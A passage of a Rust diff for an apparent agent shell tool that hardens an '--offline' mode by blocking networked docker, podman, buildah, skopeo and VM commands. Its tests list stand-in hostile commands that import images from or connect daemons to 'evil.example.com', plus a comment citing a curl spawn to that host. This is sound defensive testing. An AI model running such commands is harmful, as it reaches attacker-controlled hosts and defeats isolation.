+                    ii += 1;
+                    continue;
+                }
+                if is_remote_container_build_context_or_source(a) {
+                    return Err(offline_blocked(
+                        operation,
+                        format!("{prog} import {a}"),
+                        "importing a container image from a non-loopback remote URL is blocked in `--offline` mode",
+                    ));
+                }
+                break;
+            }
         }
         "run" | "create" => {
             let run_opts = extract_docker_run_options_before_image(sub_args);
@@ -4440,69 +5304,190 @@ fn check_offline_container_cli(
                 ));
             }
         }
-        "build" | "buildx" => {
-            let effective_args = if sub == "buildx" {
-                let bx_sub = sub_args
-                    .iter()
-                    .find(|a| !a.starts_with('-'))
-                    .map(|s| s.to_ascii_lowercase());
-                if matches!(bx_sub.as_deref(), Some("imagetools" | "bake")) {
-                    return Err(offline_blocked(
-                        operation,
-                        format!("{prog} buildx {}", bx_sub.unwrap_or_default()),
-                        "networked `buildx` subcommand is blocked in `--offline` mode",
-                    ));
+        "build" => {
+            check_offline_container_build_subargs(
+                &format!("{prog} build"),
+                sub_args,
+                false,
+                operation,
+            )?;
+        }
+        "buildx" => {
+            let mut bi = 0usize;
+            let mut bx_sub: Option<(String, &[String])> = None;
+            while bi < sub_args.len() {
+                let a = sub_args[bi].as_str();
+                if a == "--" {
+                    break;
                 }
-                if bx_sub.as_deref() != Some("build") {
-                    return Ok(());
+                if a == "--builder" {
+                    bi += 2;
+                    continue;
                 }
-                sub_args
-            } else {
-                sub_args
-            };
-            if effective_args.iter().any(|a| {
-                a == "--push" || a == "--pull" || a == "--pull=true" || a == "--pull=always"
-            }) {
-                return Err(offline_blocked(
-                    operation,
-                    format!("{prog} {sub}"),
-                    "`--push` and image pulling are blocked during container build in `--offline` mode",
-                ));
+                if a.starts_with('-') {
+                    bi += 1;
+                    continue;
+                }
+                bx_sub = Some((a.to_ascii_lowercase(), &sub_args[bi + 1..]));
+                break;
             }
-            let net_none = has_cli_option_value(effective_args, &["--network"], &["none"]);
-            let pull_disabled =
-                has_cli_option_value(effective_args, &["--pull"], &["false", "never"]);
-            if !net_none || !pull_disabled {
-                return Err(offline_blocked(
-                    operation,
-                    format!("{prog} {sub}"),
-                    format!(
-                        "`{prog} {sub}` requires `--network=none` and `--pull=never` (or `--pull=false`) in `--offline` mode"
-                    ),
-                ));
+            if let Some((bx_cmd, bx_tail)) = bx_sub {
+                match bx_cmd.as_str() {
+                    "build" => {
+                        check_offline_container_build_subargs(
+                            &format!("{prog} buildx build"),
+                            bx_tail,
+                            false,
+                            operation,
+                        )?;
+                    }
+                    "ls" | "version" | "inspect" | "du" | "prune" | "rm" | "stop" | "use" => {}
+                    _ => {
+                        return Err(offline_blocked(
+                            operation,
+                            format!("{prog} buildx {bx_cmd}"),
+                            "networked `buildx` subcommand is blocked in `--offline` mode",
+                        ));
+                    }
+                }
             }
         }
         "compose" => {
-            return check_offline_compose_subargs(&format!("{prog} compose"), sub_args, operation);
+            return check_offline_compose_subargs(
+                &format!("{prog} compose"),
+                sub_args,
+                cwd,
+                operation,
+            );
         }
-        "container" | "image" => {
-            if let Some(nested) = sub_args
+        "container" | "image" | "builder" => {
+            if let Some((nested_idx, nested)) = sub_args
                 .iter()
-                .find(|a| !a.starts_with('-'))
-                .map(|s| s.to_ascii_lowercase())
+                .enumerate()
+                .find(|(_, a)| !a.starts_with('-'))
+                .map(|(idx, s)| (idx, s.to_ascii_lowercase()))
             {
+                if sub == "builder" && matches!(nested.as_str(), "bake" | "imagetools" | "create") {
+                    return Err(offline_blocked(
+                        operation,
+                        format!("{prog} builder {nested}"),
+                        "networked `builder` subcommand is blocked in `--offline` mode",
+                    ));
+                }
                 if matches!(
                     nested.as_str(),
-                    "pull" | "push" | "run" | "create" | "build" | "exec"
+                    "pull"
+                        | "push"
+                        | "login"
+                        | "search"
+                        | "run"
+                        | "create"
+                        | "build"
+                        | "exec"
+                        | "start"
+                        | "restart"
+                        | "unpause"
+                        | "attach"
+                        | "import"
                 ) {
-                    let mut synthetic = Vec::with_capacity(sub_args.len());
-                    synthetic.extend(sub_args.iter().cloned());
+                    let synthetic: Vec<String> = sub_args[nested_idx..].to_vec();
                     return check_offline_container_cli(
                         prog,
                         &synthetic,
                         any_arg_has_cmd_sub,
+                        env,
+                        cwd,
                         operation,
                     );
+                }
+            }
+        }
+        "pod" => {
+            let pod_sub = sub_args
+                .iter()
+                .find(|a| !a.starts_with('-'))
+                .map(|s| s.to_ascii_lowercase());
+            match pod_sub.as_deref() {
+                Some("start" | "restart" | "unpause") => {
+                    return Err(offline_blocked(
+                        operation,
+                        format!("{prog} pod {}", pod_sub.unwrap_or_default()),
+                        "starting or unpausing an existing pod with unverified network mode is blocked in `--offline` mode",
+                    ));
+                }
+                Some("create")
+                    if !has_cli_option_value(sub_args, &["--network", "--net"], &["none"]) =>
+                {
+                    return Err(offline_blocked(
+                        operation,
+                        format!("{prog} pod create"),
+                        format!(
+                            "`{prog} pod create` requires `--network=none` in `--offline` mode"
+                        ),
+                    ));
+                }
+                _ => {}
+            }
+        }
+        "kube" | "play" => {
+            let k_sub = sub_args
+                .iter()
+                .find(|a| !a.starts_with('-'))
+                .map(|s| s.to_ascii_lowercase());
+            if sub == "play" || matches!(k_sub.as_deref(), Some("play" | "apply")) {
+                return Err(offline_blocked(
+                    operation,
+                    format!("{prog} {sub}"),
+                    "starting pod workloads via `kube play`/`apply` without verified `--network=none` isolation is blocked in `--offline` mode",
+                ));
+            }
+        }
+        "context" => {
+            let mut ci = 0usize;
+            while ci < sub_args.len() && sub_args[ci].starts_with('-') {
+                ci += 1;
+            }
+            if let Some(ctx_sub) = sub_args.get(ci).map(|s| s.to_ascii_lowercase()) {
+                match ctx_sub.as_str() {
+                    "ls" | "list" | "show" | "inspect" => {}
+                    "use" => {
+                        let target = sub_args[ci + 1..]
+                            .iter()
+                            .find(|a| !a.starts_with('-'))
+                            .map(|s| s.trim());
+                        if !target.is_some_and(|t| t.eq_ignore_ascii_case("default")) {
+                            return Err(offline_blocked(
+                                operation,
+                                format!("{prog} context use"),
+                                "switching to a non-default container context is blocked in `--offline` mode",
+                            ));
+                        }
+                    }
+                    _ => {
+                        return Err(offline_blocked(
+                            operation,
+                            format!("{prog} context {ctx_sub}"),
+                            "mutating container contexts is blocked in `--offline` mode",
+                        ));
+                    }
+                }
+            }
+        }
+        "machine" => {
+            let m_sub = sub_args
+                .iter()
+                .find(|a| !a.starts_with('-'))
+                .map(|s| s.to_ascii_lowercase());
+            if let Some(m_cmd) = m_sub {
+                if !matches!(
+                    m_cmd.as_str(),
+                    "list" | "ls" | "info" | "inspect" | "stop" | "help"
+                ) {
+                    return Err(offline_blocked(
+                        operation,
+                        format!("{prog} machine {m_cmd}"),
+                        "`machine` VM provisioning/shell/start subcommand is blocked in `--offline` mode",
+                    ));
                 }
             }
         }
@@ -4511,12 +5496,23 @@ fn check_offline_container_cli(
     Ok(())
 }
 
-fn check_offline_compose_subargs(label: &str, args: &[String], operation: &str) -> Result<()> {
+fn check_offline_compose_subargs(
+    label: &str,
+    args: &[String],
+    cwd: Option<&std::path::Path>,
+    operation: &str,
+) -> Result<()> {
     let mut i = 0usize;
     let mut sub = None;
-    let mut sub_tail: &[String] = &[];
     while i < args.len() {
         let a = args[i].as_str();
+        if a == "--" {
+            break;
+        }
+        if let Some(step) = validate_offline_daemon_flag_at(label, args, i, cwd, operation)? {
+            i += step;
+            continue;
+        }
         if matches!(
             a,
             "-f" | "--file"
@@ -4525,6 +5521,9 @@ fn check_offline_compose_subargs(label: &str, args: &[String], operation: &str) 
                 | "--project-directory"
                 | "--env-file"
                 | "--profile"
+                | "--progress"
+                | "--ansi"
+                | "--parallel"
         ) {
             i += 2;
             continue;
@@ -4534,7 +5533,6 @@ fn check_offline_compose_subargs(label: &str, args: &[String], operation: &str) 
             continue;
         }
         sub = Some(a.to_ascii_lowercase());
-        sub_tail = &args[i + 1..];
         break;
     }
     let Some(sub) = sub else {
@@ -4546,20 +5544,14 @@ fn check_offline_compose_subargs(label: &str, args: &[String], operation: &str) 
             format!("{label} {sub}"),
             format!("`{label} {sub}` is blocked in `--offline` mode"),
         )),
-        "up" | "run" => {
-            let has_no_build = sub_tail.iter().any(|a| a == "--no-build");
-            let pull_never = has_cli_option_value(sub_tail, &["--pull"], &["never"]);
-            if !has_no_build || !pull_never {
-                return Err(offline_blocked(
-                    operation,
-                    format!("{label} {sub}"),
-                    format!(
-                        "`{label} {sub}` requires `--no-build` and `--pull=never` in `--offline` mode"
-                    ),
-                ));
-            }
-            Ok(())
-        }
+        "up" | "run" | "create" | "start" | "restart" | "unpause" | "exec" | "attach"
+        | "watch" => Err(offline_blocked(
+            operation,
+            format!("{label} {sub}"),
+            format!(
+                "`{label} {sub}` starts or attaches to compose services with bridged/unverified networking and is blocked in `--offline` mode (use `docker/podman run --network=none --pull=never`)"
+            ),
+        )),
         _ => Ok(()),
     }
 }
@@ -5282,8 +6274,168 @@ fn check_offline_package_or_build_cli(
                 }
             }
         }
-        "docker" | "podman" | "nerdctl" | "docker-compose" | "podman-compose" => {
-            check_offline_container_cli(prog, args, any_arg_has_cmd_sub, operation)?;
+        "docker" | "podman" | "nerdctl" | "nerdctl.lima" | "finch" | "docker-compose"
+        | "podman-compose" => {
+            check_offline_container_cli(prog, args, any_arg_has_cmd_sub, env, cwd, operation)?;
+        }
+        "buildah" => {
+            if any_arg_has_cmd_sub {
+                return Err(offline_blocked(
+                    operation,
+                    prog,
+                    "command substitution in `buildah` arguments is blocked in `--offline` mode",
+                ));
+            }
+            check_offline_container_daemon_env(prog, env, cwd, operation)?;
+            check_offline_container_pre_subcommand_flags(prog, args, cwd, operation)?;
+            if let (Some(sub), sub_args) = find_docker_subcommand_and_tail(args) {
+                match sub.as_str() {
+                    "pull" | "push" | "login" => {
+                        return Err(offline_blocked(
+                            operation,
+                            format!("buildah {sub}"),
+                            "container registry network command is blocked in `--offline` mode",
+                        ));
+                    }
+                    "from" => {
+                        let pull_disabled =
+                            has_cli_option_value(sub_args, &["--pull"], &["false", "never"])
+                                || sub_args.iter().any(|a| a == "--pull-never");
+                        if !pull_disabled {
+                            return Err(offline_blocked(
+                                operation,
+                                "buildah from",
+                                "`buildah from` requires `--pull=never` or `--pull-never` in `--offline` mode",
+                            ));
+                        }
+                    }
+                    "bud" | "build" | "build-using-dockerfile" => {
+                        check_offline_container_build_subargs(
+                            &format!("buildah {sub}"),
+                            sub_args,
+                            true,
+                            operation,
+                        )?;
+                    }
+                    "run"
+                        if !has_cli_option_value(sub_args, &["--network", "--net"], &["none"]) =>
+                    {
+                        return Err(offline_blocked(
+                            operation,
+                            "buildah run",
+                            "`buildah run` requires `--network=none` in `--offline` mode",
+                        ));
+                    }
+                    _ => {}
+                }
+            }
+        }
+        "skopeo" => {
+            if any_arg_has_cmd_sub {
+                return Err(offline_blocked(
+                    operation,
+                    prog,
+                    "command substitution in `skopeo` arguments is blocked in `--offline` mode",
+                ));
+            }
+            if matches!(first_sub.as_deref(), Some("login" | "sync" | "list-tags")) {
+                return Err(offline_blocked(
+                    operation,
+                    format!("skopeo {}", first_sub.unwrap_or_default()),
+                    "`skopeo` remote registry command is blocked in `--offline` mode",
+                ));
+            }
+            for a in args {
+                if let Some(rest) = a
+                    .strip_prefix("docker://")
+                    .or_else(|| a.strip_prefix("DOCKER://"))
+                {
+                    let host_port = rest.split('/').next().unwrap_or("");
+                    let host = extract_host_from_host_port(host_port);
+                    if !is_loopback_host_literal(&host) {
+                        return Err(offline_blocked(
+                            operation,
+                            format!("skopeo {a}"),
+                            "non-loopback `docker://` registry transport is blocked in `--offline` mode",
+                        ));
+                    }
+                }
+            }
+        }
+        "crane" | "oras" => {
+            let only_info = matches!(first_sub.as_deref(), Some("version" | "help"))
+                || (first_sub.is_none()
+                    && args
+                        .iter()
+                        .all(|a| matches!(a.as_str(), "--version" | "-v" | "--help" | "-h")));
+            if any_arg_has_cmd_sub || !only_info {
+                return Err(offline_blocked(
+                    operation,
+                    prog,
+                    format!("`{prog}` OCI registry network command is blocked in `--offline` mode"),
+                ));
+            }
+        }
+        "lima" | "limactl" | "colima" => {
+            if any_arg_has_cmd_sub {
+                return Err(offline_blocked(
+                    operation,
+                    prog,
+                    format!(
+                        "command substitution in `{prog}` arguments is blocked in `--offline` mode"
+                    ),
+                ));
+            }
+            let allowed_info = if prog == "lima" {
+                first_sub.is_none()
+                    && !args.is_empty()
+                    && args
+                        .iter()
+                        .all(|a| matches!(a.as_str(), "--version" | "-v" | "--help" | "-h"))
+            } else {
+                matches!(
+                    first_sub.as_deref(),
+                    Some("list" | "ls" | "status" | "stop" | "version" | "info" | "help")
+                ) || (first_sub.is_none()
+                    && args
+                        .iter()
+                        .all(|a| matches!(a.as_str(), "--version" | "-v" | "--help" | "-h")))
+            };
+            if !allowed_info {
+                return Err(offline_blocked(
+                    operation,
+                    format!("{prog} {}", first_sub.unwrap_or_default()),
+                    format!(
+                        "`{prog}` VM start/provisioning/shell execution is blocked in `--offline` mode"
+                    ),
+                ));
+            }
+        }
+        "ctr" | "crictl" => {
+            if any_arg_has_cmd_sub {
+                return Err(offline_blocked(
+                    operation,
+                    prog,
+                    format!(
+                        "command substitution in `{prog}` arguments is blocked in `--offline` mode"
+                    ),
+                ));
+            }
+            let sub_has_net_or_run = args.iter().any(|a| {
+                matches!(
+                    a.to_ascii_lowercase().as_str(),
+                    "pull" | "push" | "fetch" | "run" | "start" | "exec" | "attach"
+                )
+            });
+            if sub_has_net_or_run {
+                return Err(offline_blocked(
+                    operation,
+                    prog,
+                    format!(
+                        "`{prog}` registry or unverified-network container operation is blocked in `--offline` mode"
+                    ),
+                ));
+            }
         }
         _ => {}
     }
@@ -5431,7 +6583,13 @@ fn check_offline_interpreter(
             } else {
                 format!("{preloaded_imports}{code_arg}")
             };
-            check_offline_interpreter_code_with_depth(&combined_code, prog, operation, depth + 1)?;
+            check_offline_interpreter_code_with_depth(
+                &combined_code,
+                prog,
+                env,
+                operation,
+                depth + 1,
+            )?;
             if let Some(bad) = args_contain_non_loopback_url(&args[i + 2..]) {
                 return Err(anyhow::Error::new(
                     crate::boot::offline_fallback::OfflineEgressBlockedError::for_endpoint(
@@ -5506,7 +6664,13 @@ fn check_offline_interpreter(
     }
 
     if !preloaded_imports.is_empty() {
-        check_offline_interpreter_code_with_depth(&preloaded_imports, prog, operation, depth + 1)?;
+        check_offline_interpreter_code_with_depth(
+            &preloaded_imports,
+            prog,
+            env,
+            operation,
+            depth + 1,
+        )?;
     }
     Ok(())
 }
@@ -6149,6 +7313,7 @@ fn check_offline_interpreter_process_spawns(
     cleaned: &str,
     cleaned_lower: &str,
     label: &str,
+    env: &HashMap<String, String>,
     operation: &str,
     depth: usize,
 ) -> Result<()> {
@@ -6252,7 +7417,7 @@ fn check_offline_interpreter_process_spawns(
                         "empty subprocess argv in interpreter code is blocked in `--offline` mode",
                     ));
                 }
-                check_offline_argv_slice(&argv, &HashMap::new(), None, operation, depth + 1)?;
+                check_offline_argv_slice(&argv, env, None, operation, depth + 1)?;
             } else if let Some(first_lit) = parse_exact_plain_quoted_literal(trimmed_cmd) {
                 // Check for `spawn("curl", ["https://evil.example"])` / `system("curl", "https://evil.example")`
                 if let Some(&second_arg) = top_args.get(1) {
@@ -6271,13 +7436,7 @@ fn check_offline_interpreter_process_spawns(
                             };
                             argv.push(lit);
                         }
-                        check_offline_argv_slice(
-                            &argv,
-                            &HashMap::new(),
-                            None,
-                            operation,
-                            depth + 1,
-                        )?;
+                        check_offline_argv_slice(&argv, env, None, operation, depth + 1)?;
                     } else if !sec_trim.contains('=') && !sec_trim.starts_with('{') {
                         let mut argv = vec![first_lit];
                         for extra in &top_args[1..] {
@@ -6290,30 +7449,12 @@ fn check_offline_interpreter_process_spawns(
                             };
                             argv.push(lit);
                         }
-                        check_offline_argv_slice(
-                            &argv,
-                            &HashMap::new(),
-                            None,
-                            operation,
-                            depth + 1,
-                        )?;
+                        check_offline_argv_slice(&argv, env, None, operation, depth + 1)?;
                     } else {
-                        check_offline_shell_recursive(
-                            &first_lit,
-                            &HashMap::new(),
-                            None,
-                            operation,
-                            depth + 1,
-                        )?;
+                        check_offline_shell_recursive(&first_lit, env, None, operation, depth + 1)?;
                     }
                 } else {
-                    check_offline_shell_recursive(
-                        &first_lit,
-                        &HashMap::new(),
-                        None,
-                        operation,
-                        depth + 1,
-                    )?;
+                    check_offline_shell_recursive(&first_lit, env, None, operation, depth + 1)?;
                 }
             } else {
                 return Err(offline_blocked(
@@ -6339,6 +7480,7 @@ fn check_offline_interpreter_process_spawns(
 fn check_offline_interpreter_code_with_depth(
     code: &str,
     label: &str,
+    env: &HashMap<String, String>,
     operation: &str,
     depth: usize,
 ) -> Result<()> {
@@ -6408,7 +7550,7 @@ fn check_offline_interpreter_code_with_depth(
     }
 
     // 3. Recursively inspect `os.system` / `subprocess.*` / `child_process.*` / `system` / `popen`.
-    check_offline_interpreter_process_spawns(&cleaned, &lower, label, operation, depth)?;
+    check_offline_interpreter_process_spawns(&cleaned, &lower, label, env, operation, depth)?;
 
     // 4. Detect ANY network/socket module or API (`socket`, `urllib`, `http.client`, `requests`,
     //    `httpx`, `aiohttp`, `fetch(`, `XMLHttpRequest`, `WebSocket`, `net.connect`,
@@ -7165,7 +8307,7 @@ fn check_offline_script_contents(
     depth: usize,
 ) -> Result<()> {
     if is_interpreter {
-        check_offline_interpreter_code_with_depth(text, label, operation, depth)?;
+        check_offline_interpreter_code_with_depth(text, label, env, operation, depth)?;
     } else {
         let non_comment: String = text
             .lines()
@@ -8743,6 +9885,20 @@ mod shard_r2_dc1_t3_t5_tests {
     #[tokio::test]
     async fn s2_1_shell_and_pty_offline_adversarial_matrix_blocks_aliased_computed_and_launcher_egress_while_allowing_loopback(
     ) {
+        let env_guard = crate::test_support::EnvGuard::capture(&[
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ]);
+        for k in [
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ] {
+            env_guard.remove(k);
+        }
         let ws = tempfile::tempdir().unwrap();
         let ws_canon = ws.path().canonicalize().unwrap();
         let ws_safety = crate::config::SafetyConfig {
@@ -8836,8 +9992,17 @@ mod shard_r2_dc1_t3_t5_tests {
             "docker build --network=none -t local:test .",
             "docker build --pull=never -t local:test .",
             "docker exec running_container sh -c 'id'",
+            "docker start stopped_bridge_container",
+            "podman restart stopped_bridge_container",
+            "docker unpause paused_bridge_container",
+            "docker attach running_container",
+            "docker network connect bridge isolated_container",
+            "docker container start stopped_bridge_container",
             "docker compose pull",
             "docker compose up -d",
+            "docker compose up --no-build --pull=never -d",
+            "docker compose start",
+            "docker build --network=none --pull=never -t local:test github.com/docker/rootfs",
             "podman run alpine:latest echo hi",
             "podman build -t local:test .",
         ];
@@ -8884,7 +10049,12 @@ mod shard_r2_dc1_t3_t5_tests {
             "docker run --network=none --pull=never alpine:latest echo ok",
             "docker build --network=none --pull=never -t local:test .",
             "docker build --network=none --pull=false -t local:test .",
-            "docker compose up --no-build --pull=never -d",
+            "docker ps",
+            "docker images",
+            "docker inspect local_container",
+            "docker logs local_container",
+            "docker compose ps",
+            "docker compose down",
             "podman run --network=none --pull=never alpine:latest echo ok",
         ];
 
@@ -8939,6 +10109,301 @@ mod shard_r2_dc1_t3_t5_tests {
             assert_eq!(pty_ok.stdout.trim(), "true|*");
 
             pty_session.close().await;
+        }
+    }
+
+    #[test]
+    fn offline_container_cli_gates_start_attach_network_connect_nested_compose_and_remote_build_context(
+    ) {
+        let env_guard = crate::test_support::EnvGuard::capture(&[
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ]);
+        for k in [
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ] {
+            env_guard.remove(k);
+        }
+        let ws = tempfile::tempdir().unwrap();
+        let ws_canon = ws.path().canonicalize().unwrap();
+        let _offline = ScopedProcessOfflineMode::enter(true);
+
+        let blocked = [
+            "docker start my_ctr",
+            "podman restart my_ctr",
+            "docker unpause my_ctr",
+            "docker attach my_ctr",
+            "nerdctl start my_ctr",
+            "finch attach my_ctr",
+            "docker network connect bridge my_ctr",
+            "podman network connect podman my_ctr",
+            "docker network create external_bridge",
+            "docker container start my_ctr",
+            "docker container restart my_ctr",
+            "docker container unpause my_ctr",
+            "docker container attach my_ctr",
+            "podman container exec my_ctr id",
+            "docker image import https://evil.example.com/rootfs.tar.gz imported:latest",
+            "docker builder build -t local:test .",
+            "docker buildx --builder custom build -t local:test .",
+            "docker build --network=none --pull=never -t local:test github.com/docker/rootfs",
+            "podman build --network=none --pull=false --build-context base=docker-image://alpine:latest -t local:test .",
+            "docker build --network=none --pull=false --cache-from type=registry,ref=example.com/cache -t local:test .",
+            "docker build --network=none --pull=never --output type=registry,ref=example.com/app -t local:test .",
+            "docker build --network=none --pull=never --output=type=registry,ref=example.com/app -t local:test .",
+            "docker build --network=none --pull=never -o type=registry,ref=example.com/app -t local:test .",
+            "docker build --network=none --pull=never -o=type=registry,ref=example.com/app -t local:test .",
+            "docker build --network=none --pull=never -otype=registry,ref=example.com/app -t local:test .",
+            "docker build --network=none --pull=never --output type=image,name=example.com/app,push=true -t local:test .",
+            "docker build --network=none --pull=never -t local:test --output",
+            "docker build --network=none --pull=never -t local:test -o",
+            "docker run --network=none --pull=never --network=host alpine echo hi",
+            "docker run --network=none --pull=never --pull=always alpine echo hi",
+            "docker -H evil.example.com:2375 ps",
+            "docker --context remote-prod ps",
+            "docker -c remote-prod ps",
+            "docker -cremote-prod ps",
+            "docker --context=remote-prod ps",
+            "docker --log-level debug --context remote-prod ps",
+            "docker --context",
+            "podman --connection remote-prod ps",
+            "podman --connection=remote-prod ps",
+            "docker-compose --context remote-prod ps",
+            "docker-compose -H tcp://evil.example.com:2375 ps",
+            "docker compose --context remote-prod ps",
+            "docker compose -H tcp://evil.example.com:2375 ps",
+            "buildah --connection remote-prod images",
+            "DOCKER_HOST=tcp://evil.example.com:2375 docker ps",
+            "DOCKER_CONTEXT=remote-prod docker ps",
+            "CONTAINER_HOST=ssh://remote.example.com podman ps",
+            "CONTAINER_CONNECTION=remote-prod podman ps",
+            "env DOCKER_HOST=tcp://evil.example.com:2375 docker ps",
+            "DOCKER_HOST=tcp://evil.example.com:2375 docker-compose ps",
+            "DOCKER_HOST=tcp://evil.example.com:2375 buildah images",
+            "docker context use remote-prod",
+            "docker compose start",
+            "docker compose restart",
+            "docker compose unpause",
+            "docker compose attach app",
+            "docker compose exec app sh",
+            "docker compose run --no-build --pull=never app sh",
+            "docker compose up --no-build --pull=never -d",
+            "docker build --network=none --pull=false --cache-from example.com/app:cache -t local:test .",
+            "docker build --network=none --pull=false --cache-to=alpine:cache -t local:test .",
+            "docker build --network=none --pull=false --cache-from type=gha -t local:test .",
+            "docker-compose start",
+            "podman-compose restart",
+            "skopeo copy docker://alpine:latest oci:local_dir",
+            "crane pull alpine:latest /tmp/out.tar",
+            "lima uname -a",
+            "colima start",
+            "limactl start default",
+        ];
+
+        for cmd in blocked {
+            let err =
+                enforce_offline_shell_command(cmd, &HashMap::new(), Some(&ws_canon), "shell_exec")
+                    .expect_err(&format!("expected `--offline` to block `{cmd}`"));
+            assert!(
+                format!("{err:#}").contains(OFFLINE_EGRESS_BLOCKED_CODE),
+                "`{cmd}` expected `{OFFLINE_EGRESS_BLOCKED_CODE}`, got: {err:#}"
+            );
+        }
+
+        // Verify explicit `env` map & inherited process env daemon targets are blocked too.
+        for (k, v, cmd) in [
+            ("DOCKER_HOST", "tcp://evil.example.com:2375", "docker ps"),
+            ("DOCKER_CONTEXT", "remote-prod", "docker ps"),
+            ("CONTAINER_HOST", "tcp://evil.example.com:2375", "podman ps"),
+            ("CONTAINER_CONNECTION", "remote-prod", "podman ps"),
+            (
+                "DOCKER_HOST",
+                "tcp://evil.example.com:2375",
+                "docker-compose ps",
+            ),
+            (
+                "DOCKER_HOST",
+                "tcp://evil.example.com:2375",
+                "buildah images",
+            ),
+        ] {
+            let mut map = HashMap::new();
+            map.insert(k.to_string(), v.to_string());
+            let err = enforce_offline_shell_command(cmd, &map, Some(&ws_canon), "shell_exec")
+                .expect_err(&format!("expected `--offline` to block {k}={v} on `{cmd}`"));
+            assert!(
+                format!("{err:#}").contains(OFFLINE_EGRESS_BLOCKED_CODE),
+                "{k}={v} `{cmd}` expected `{OFFLINE_EGRESS_BLOCKED_CODE}`, got: {err:#}"
+            );
+        }
+
+        env_guard.set("DOCKER_HOST", "tcp://evil.example.com:2375");
+        for inherited_cmd in [
+            "docker ps",
+            "DOCKER_HOST=unix:///var/run/docker.sock true; docker ps",
+        ] {
+            let err = enforce_offline_shell_command(
+                inherited_cmd,
+                &HashMap::new(),
+                Some(&ws_canon),
+                "shell_exec",
+            )
+            .expect_err(&format!(
+                "expected inherited remote DOCKER_HOST to block `{inherited_cmd}`"
+            ));
+            assert!(
+                format!("{err:#}").contains(OFFLINE_EGRESS_BLOCKED_CODE),
+                "`{inherited_cmd}` expected `{OFFLINE_EGRESS_BLOCKED_CODE}`, got: {err:#}"
+            );
+        }
+        env_guard.remove("DOCKER_HOST");
+
+        let allowed = [
+            "docker ps",
+            "docker images",
+            "docker inspect my_ctr",
+            "docker logs --tail 50 my_ctr",
+            "docker container ls -a",
+            "docker image inspect alpine:3.20",
+            "docker image import ./local_rootfs.tar local:imported",
+            "docker network ls",
+            "docker network inspect bridge",
+            "docker network disconnect bridge my_ctr",
+            "docker network create --internal offline_isolated_net",
+            "docker compose ps",
+            "docker compose config",
+            "docker compose logs app",
+            "docker compose stop",
+            "docker compose down",
+            "podman-compose ps",
+            "docker run --network=none --pull=never alpine echo hi",
+            "podman run --net=none --pull=never alpine echo hi",
+            "docker build --network=none --pull=false -t local:test .",
+            "docker build --network=none --pull=false --cache-from type=local,src=./cache -t local:test .",
+            "docker build --network=none --pull=false --cache-to=type=local,dest=./cache -t local:test .",
+            "docker build --network=none --pull=never --output type=local,dest=./dist -t local:test .",
+            "docker build --network=none --pull=never --output type=tar,dest=./out.tar -t local:test .",
+            "docker build --network=none --pull=false -o ./dist -t local:test .",
+            "docker build --network=none --pull=false -o - -t local:test .",
+            "docker builder build --network=none --pull=never -t local:test .",
+            "docker --context default ps",
+            "docker -c default ps",
+            "docker --context=default ps",
+            "docker -H unix:///var/run/docker.sock ps",
+            "docker -H tcp://127.0.0.1:2375 ps",
+            "docker -H 127.0.0.1:2375 ps",
+            "docker-compose --context default -H tcp://127.0.0.1:2375 ps",
+            "skopeo copy oci:src_dir oci:dst_dir",
+            "crane version",
+            "lima --version",
+            "colima status",
+            "limactl list",
+        ];
+
+        for cmd in allowed {
+            enforce_offline_shell_command(cmd, &HashMap::new(), Some(&ws_canon), "shell_exec")
+                .unwrap_or_else(|e| {
+                    panic!("expected `--offline` to allow local/isolated command `{cmd}`: {e:#}")
+                });
+        }
+
+        let mut allowed_env = HashMap::new();
+        allowed_env.insert(
+            "DOCKER_HOST".to_string(),
+            "tcp://127.0.0.1:2375".to_string(),
+        );
+        allowed_env.insert("DOCKER_CONTEXT".to_string(), "default".to_string());
+        enforce_offline_shell_command("docker ps", &allowed_env, Some(&ws_canon), "shell_exec")
+            .expect("loopback DOCKER_HOST and DOCKER_CONTEXT=default must be allowed offline");
+
+        // C4: `--config <dir>` and `DOCKER_CONFIG=<dir>` must fail closed when `config.json`
+        // points `currentContext` at a remote or unverifiable daemon, while permitting verified
+        // local-socket contexts (like macOS Docker Desktop `desktop-linux`).
+        let remote_cfg_dir = ws_canon.join("remote_docker_cfg");
+        let remote_meta_dir = remote_cfg_dir.join("contexts/meta/deadbeef");
+        std::fs::create_dir_all(&remote_meta_dir).unwrap();
+        std::fs::write(
+            remote_cfg_dir.join("config.json"),
+            r#"{"currentContext":"prod-remote"}"#,
+        )
+        .unwrap();
+        std::fs::write(
+            remote_meta_dir.join("meta.json"),
+            r#"{"Name":"prod-remote","Endpoints":{"docker":{"Host":"tcp://evil.example.com:2375"}}}"#,
+        )
+        .unwrap();
+        for bad_cfg_cmd in [
+            format!("docker --config {} ps", remote_cfg_dir.display()),
+            format!("docker --config={} ps", remote_cfg_dir.display()),
+            format!("DOCKER_CONFIG={} docker ps", remote_cfg_dir.display()),
+        ] {
+            let err = enforce_offline_shell_command(
+                &bad_cfg_cmd,
+                &HashMap::new(),
+                Some(&ws_canon),
+                "shell_exec",
+            )
+            .expect_err(&format!(
+                "expected remote DOCKER_CONFIG to block `{bad_cfg_cmd}`"
+            ));
+            assert!(
+                format!("{err:#}").contains(OFFLINE_EGRESS_BLOCKED_CODE),
+                "`{bad_cfg_cmd}` expected `{OFFLINE_EGRESS_BLOCKED_CODE}`, got: {err:#}"
+            );
+        }
+
+        let local_cfg_dir = ws_canon.join("local_docker_cfg");
+        let local_meta_dir = local_cfg_dir.join("contexts/meta/cafebabe");
+        std::fs::create_dir_all(&local_meta_dir).unwrap();
+        std::fs::write(
+            local_cfg_dir.join("config.json"),
+            r#"{"currentContext":"desktop-linux"}"#,
+        )
+        .unwrap();
+        std::fs::write(
+            local_meta_dir.join("meta.json"),
+            r#"{"Name":"desktop-linux","Endpoints":{"docker":{"Host":"unix:///var/run/docker.sock"}}}"#,
+        )
+        .unwrap();
+        for ok_cfg_cmd in [
+            format!("docker --config {} ps", local_cfg_dir.display()),
+            format!("DOCKER_CONFIG={} docker ps", local_cfg_dir.display()),
+        ] {
+            enforce_offline_shell_command(
+                &ok_cfg_cmd,
+                &HashMap::new(),
+                Some(&ws_canon),
+                "shell_exec",
+            )
